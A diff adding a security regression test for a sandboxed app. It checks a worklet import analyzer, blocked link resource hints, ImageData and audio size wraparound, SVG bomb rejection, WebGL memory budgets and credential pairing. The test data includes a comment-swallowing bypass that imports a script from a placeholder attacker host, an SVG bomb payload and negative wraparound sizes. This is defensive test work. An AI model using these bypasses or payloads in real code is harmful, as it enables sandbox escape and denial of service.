@@ -8091,3 +8091,254 @@ test("worklet analyzer blocks arrow-block ASI desync across (, [, template, and 
     assert.equal(rl.allow(70_001), true, "deep link after 60s window expires must be allowed");
   }
 });
+
+test("worklet extends regex lexing, WebIDL ToUint32 audio/ImageData bounds, WebGL drawingBufferStorage/OVR_multiview2/lose_context, SVG/CSS sinks, <link> block, and provider credential isolation", async () => {
+  // 1. Worklet lexer recognizes RegExp literal after `extends` (preventing comment-swallow import bypass).
+  const extendsBypassSrc = `0 && class extends /\\/*/ {}\nimport "https://evil.example/bypass.js";\n// */\n`;
+  const analyzer = createWorkletModuleAnalyzer();
+  const analyzed = analyzer(extendsBypassSrc);
+  assert.ok(
+    analyzed.specifiers.some((s) => s.value === "https://evil.example/bypass.js"),
+    "worklet analyzer must detect static import after `class extends /\\/*/`",
+  );
+
+  // 2. BLOCKED_SANDBOX_INSERTION_TAGS blocks <link> DOM insertion (preventing dns-prefetch/preconnect bypass).
+  const { BLOCKED_SANDBOX_INSERTION_TAGS } = await import("../../shared/frame-sandbox.ts");
+  assert.equal(BLOCKED_SANDBOX_INSERTION_TAGS.has("link"), true, "<link> DOM insertion must be blocked in sandboxed frames");
+
+  // 3. Isolated child-process tests for graphics-budget & audio-budget WebIDL ToUint32, WebGL, and SVG/CSS sinks.
+  const graphicsScript = `
+    import assert from "node:assert/strict";
+    import { installGraphicsAllocationGuards } from "./shared/graphics-budget.ts";
+
+    class FakeImageData {
+      width;
+      height;
+      constructor(a, b, c) {
+        if (ArrayBuffer.isView(a)) {
+          this.width = b >>> 0;
+          this.height = c === undefined ? a.length / (4 * this.width) : c >>> 0;
+        } else {
+          this.width = a >>> 0;
+          this.height = b >>> 0;
+        }
+      }
+    }
+    class FakeElement {
+      _attrs = new Map();
+      _tag;
+      constructor(tag = "rect") { this._tag = tag; }
+      get localName() { return this._tag; }
+      get tagName() { return this._tag.toUpperCase(); }
+      setAttribute(name, val) { this._attrs.set(String(name).toLowerCase(), String(val)); }
+      setAttributeNS(_ns, name, val) { this._attrs.set(String(name).toLowerCase(), String(val)); }
+    }
+    class FakeCanvas extends FakeElement {
+      _w = 1;
+      _h = 1;
+      constructor() { super("canvas"); }
+      get width() { return this._w; }
+      set width(v) { this._w = Number(v); }
+      get height() { return this._h; }
+      set height(v) { this._h = Number(v); }
+    }
+    class FakeLink extends FakeElement {
+      _rel = "";
+      _href = "";
+      _imageSrcset = "";
+      constructor() { super("link"); }
+      get rel() { return this._rel; }
+      set rel(v) { this._rel = String(v); }
+      get relList() { return {}; }
+      get href() { return this._href; }
+      set href(v) { this._href = String(v); }
+      get imageSrcset() { return this._imageSrcset; }
+      set imageSrcset(v) { this._imageSrcset = String(v); }
+    }
+    class FakeCssStyle {
+      _map = new Map();
+      getPropertyValue(p) { return this._map.get(p) ?? ""; }
+      setProperty(p, v) { this._map.set(p, String(v)); }
+      get fill() { return this.getPropertyValue("fill"); }
+      set fill(v) { this.setProperty("fill", v); }
+      get stroke() { return this.getPropertyValue("stroke"); }
+      set stroke(v) { this.setProperty("stroke", v); }
+    }
+    class FakeWebGL2 {
+      drawingBufferWidth = 1;
+      drawingBufferHeight = 1;
+      _boundTex = null;
+      _boundFbo = null;
+      _fboAttach = new Map();
+      createTexture() { return { kind: "tex" }; }
+      createFramebuffer() { return { kind: "fbo" }; }
+      bindTexture(_t, tex) { this._boundTex = tex; }
+      bindFramebuffer(_t, fbo) { this._boundFbo = fbo; }
+      texStorage3D() {}
+      deleteTexture(tex) {
+        if (this._boundFbo && this._fboAttach.get(this._boundFbo) === tex) this._fboAttach.delete(this._boundFbo);
+      }
+      deleteFramebuffer(fbo) { this._fboAttach.delete(fbo); }
+      getParameter(p) {
+        if (p === 0x8c1d) return this._boundTex; // TEXTURE_BINDING_2D_ARRAY
+        if (p === 0x8ca6 || p === 0x8caa) return this._boundFbo;
+        if (p === 0x8cdf) return 8;
+        return null;
+      }
+      getFramebufferAttachmentParameter(_t, _att, pname) {
+        const obj = this._boundFbo ? this._fboAttach.get(this._boundFbo) : null;
+        if (pname === 0x8cd0) return obj ? 0x1702 : 0;
+        if (pname === 0x8cd1) return obj ?? null;
+        return 0;
+      }
+      drawingBufferStorage(_fmt, w, h) {
+        this.drawingBufferWidth = w;
+        this.drawingBufferHeight = h;
+      }
+      getExtension(name) {
+        if (name.toLowerCase() === "webgl_lose_context") return { loseContext() {} };
+        if (name.toLowerCase() === "ovr_multiview2") {
+          const ctx = this;
+          return {
+            framebufferTextureMultiviewOVR(_target, _att, tex) {
+              if (ctx._boundFbo) ctx._fboAttach.set(ctx._boundFbo, tex);
+            },
+          };
+        }
+        return null;
+      }
+    }
+
+    globalThis.ImageData = FakeImageData;
+    globalThis.Element = FakeElement;
+    globalThis.HTMLCanvasElement = FakeCanvas;
+    globalThis.HTMLLinkElement = FakeLink;
+    globalThis.CSSStyleDeclaration = FakeCssStyle;
+    globalThis.WebGL2RenderingContext = FakeWebGL2;
+
+    const { webgl } = installGraphicsAllocationGuards({ maxDim: 4096, maxLiveWebglBytes: 64 * 1024 * 1024 });
+
+    // A. ImageData ToUint32 negative wraparound must be rejected.
+    const arr = new Uint8ClampedArray(4 * 8192 * 2);
+    assert.throws(() => new globalThis.ImageData(arr, -(2 ** 32 - 8192), 2), /exceed 4096/);
+    assert.throws(() => new globalThis.ImageData(arr, 2, -(2 ** 32 - 8192)), /exceed 4096/);
+
+    // B. HTMLLinkElement rel resource hints & relList mutations must be blocked (while preserving Vite's modulepreload probe).
+    const link = new FakeLink();
+    assert.throws(() => { link.rel = "preconnect"; }, /resource-hint/);
+    assert.throws(() => { link.setAttribute("rel", "dns-prefetch"); }, /resource-hint/);
+    assert.equal(link.relList.supports("modulepreload"), true);
+    assert.throws(() => { link.relList.add("preconnect"); }, /disabled/);
+
+    // C. SVG presentation attributes & CSSStyleDeclaration fill/stroke must reject SVG/PNG bombs.
+    const svgBomb = "data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg'><image href='data:image/png;base64,AA=='/></svg>";
+    const rect = new FakeElement("rect");
+    assert.throws(() => rect.setAttribute("mask", 'url("' + svgBomb + '")'), /rejected/);
+    assert.throws(() => rect.setAttribute("filter", 'url("' + svgBomb + '")'), /rejected/);
+    assert.throws(() => rect.setAttribute("fill", 'url("' + svgBomb + '")'), /rejected/);
+    const style = new FakeCssStyle();
+    assert.throws(() => { style.fill = 'url("' + svgBomb + '")'; }, /rejected/);
+    assert.throws(() => { style.stroke = 'url("' + svgBomb + '")'; }, /rejected/);
+
+    // D. WebGL2 drawingBufferStorage must enforce maxDim & bill webglBudget.
+    const gl = new FakeWebGL2();
+    assert.throws(() => gl.drawingBufferStorage(0x8058 /* RGBA8 */, 8192, 2048), /maximum dimension/);
+    gl.drawingBufferStorage(0x8058 /* RGBA8 */, 2048, 2048); // 16 MiB
+    assert.equal(webgl.liveBytes(), 16 * 1024 * 1024);
+
+    // E. WEBGL_lose_context must be blocked.
+    assert.equal(gl.getExtension("WEBGL_lose_context"), null);
+
+    // F. OVR_multiview2.framebufferTextureMultiviewOVR must retain texture VRAM after deleteTexture.
+    const mv = gl.getExtension("OVR_multiview2");
+    const tex = gl.createTexture();
+    gl.bindTexture(0x8c1a /* TEXTURE_2D_ARRAY */, tex);
+    gl.texStorage3D(0x8c1a, 1, 0x8058, 2048, 2048, 2); // 32 MiB
+    const fbo = gl.createFramebuffer();
+    gl.bindFramebuffer(0x8d40, fbo);
+    mv.framebufferTextureMultiviewOVR(0x8d40, 0x8ce0, tex, 0, 0, 2);
+    gl.bindFramebuffer(0x8d40, null);
+    gl.deleteTexture(tex);
+    assert.equal(webgl.liveBytes(), 48 * 1024 * 1024, "OVR_multiview2 FBO must retain deleted texture VRAM");
+    gl.deleteFramebuffer(fbo);
+    assert.equal(webgl.liveBytes(), 16 * 1024 * 1024, "deleting FBO releases retained texture VRAM");
+    console.log("GRAPHICS_PASS_OK");
+  `;
+  const gRun = spawnSync(process.execPath, ["--input-type=module", "-e", graphicsScript], { encoding: "utf8", timeout: 15000 });
+  assert.equal(gRun.status, 0, `graphics budget test failed:\n${gRun.stderr}`);
+  assert.match(gRun.stdout, /GRAPHICS_PASS_OK/);
+
+  const audioScript = `
+    import assert from "node:assert/strict";
+    import { installAudioAllocationGuards } from "./shared/audio-budget.ts";
+
+    class FakeAudioNode {
+      _cc = 2;
+      _ccm = "max";
+      get channelCount() { return this._cc; }
+      set channelCount(v) { this._cc = v >>> 0; }
+      get channelCountMode() { return this._ccm; }
+      set channelCountMode(v) { this._ccm = String(v); }
+    }
+    class FakeDelayNode extends FakeAudioNode {
+      constructor(_ctx, opts = {}) {
+        super();
+        if (opts.channelCount !== undefined) this._cc = opts.channelCount >>> 0;
+        if (opts.channelCountMode !== undefined) this._ccm = opts.channelCountMode;
+      }
+    }
+    class FakeBaseAudioContext {
+      sampleRate = 48000;
+      createDelay(maxDelayTime = 1) { return new FakeDelayNode(this, { maxDelayTime }); }
+    }
+    globalThis.AudioNode = FakeAudioNode;
+    globalThis.DelayNode = FakeDelayNode;
+    globalThis.BaseAudioContext = FakeBaseAudioContext;
+
+    const { liveSamples } = installAudioAllocationGuards({ maxSamples: 32_000_000 });
+    const ctx = new FakeBaseAudioContext();
+    // Negative ToUint32 wraparound -(2**32 - 32) => 32 channels (15,360,000 samples for 10s @ 48kHz), NOT 8 channels (3,840,000).
+    const d1 = new globalThis.DelayNode(ctx, { maxDelayTime: 10, channelCount: -(2 ** 32 - 32), channelCountMode: "explicit" });
+    assert.equal(d1.channelCount, 32);
+    assert.equal(liveSamples(), 10 * 48000 * 32, "DelayNode constructor must bill ToUint32-normalized 32 channels");
+
+    const d2 = ctx.createDelay(10);
+    d2.channelCountMode = "explicit";
+    d2.channelCount = -(2 ** 32 - 32);
+    assert.equal(d2.channelCount, 32);
+    assert.equal(liveSamples(), 2 * 10 * 48000 * 32, "AudioNode.channelCount setter must bill ToUint32-normalized 32 channels");
+    console.log("AUDIO_UINT32_OK");
+  `;
+  const aRun = spawnSync(process.execPath, ["--input-type=module", "-e", audioScript], { encoding: "utf8", timeout: 15000 });
+  assert.equal(aRun.status, 0, `audio ToUint32 test failed:\n${aRun.stderr}`);
+  assert.match(aRun.stdout, /AUDIO_UINT32_OK/);
+
+  // 4. Provider credential pairing isolation (no cross-source Claude Code mixing, no implicit OPENAI_API_KEY on custom Codex hosts).
+  const { resolveClaudeCodeGateway, resolveCodexEnvKeyName } = await import("../../electron/ipc-guard.ts");
+  // Env base URL must not pair with settings.json auth token or env ANTHROPIC_API_KEY.
+  const mixed1 = resolveClaudeCodeGateway(
+    { ANTHROPIC_BASE_URL: "https://gateway-a.example", ANTHROPIC_API_KEY: "sk-ant-native" },
+    { ANTHROPIC_BASE_URL: "https://gateway-b.example", ANTHROPIC_AUTH_TOKEN: "tok-gateway-b" },
+  );
+  assert.equal(mixed1.baseUrl, "https://gateway-a.example");
+  assert.equal(mixed1.token, undefined, "env baseUrl must not borrow settings.json token or ANTHROPIC_API_KEY");
+  // Settings base URL must not fall back to env ANTHROPIC_API_KEY.
+  const mixed2 = resolveClaudeCodeGateway(
+    { ANTHROPIC_API_KEY: "sk-ant-native" },
+    { ANTHROPIC_BASE_URL: "http://127.0.0.1:4000" },
+  );
+  assert.equal(mixed2.baseUrl, "http://127.0.0.1:4000");
+  assert.equal(mixed2.token, undefined, "settings baseUrl must not inherit env ANTHROPIC_API_KEY");
+  // Matching single-source env pair succeeds.
+  const okEnv = resolveClaudeCodeGateway(
+    { ANTHROPIC_BASE_URL: "https://gateway-a.example", ANTHROPIC_AUTH_TOKEN: "tok-a" },
+    { ANTHROPIC_BASE_URL: "https://gateway-b.example", ANTHROPIC_AUTH_TOKEN: "tok-b" },
+  );
+  assert.equal(okEnv.baseUrl, "https://gateway-a.example");
+  assert.equal(okEnv.token, "tok-a");
+  // Codex defaults missing env_key to OPENAI_API_KEY only for https://api.openai.com.
+  assert.equal(resolveCodexEnvKeyName("https://api.openai.com/v1", undefined), "OPENAI_API_KEY");
+  assert.equal(resolveCodexEnvKeyName("http://127.0.0.1:8080/v1", undefined), undefined);
+  assert.equal(resolveCodexEnvKeyName("https://custom-proxy.example/v1", undefined), undefined);
+  assert.equal(resolveCodexEnvKeyName("https://custom-proxy.example/v1", "MY_PROXY_KEY"), "MY_PROXY_KEY");
+});
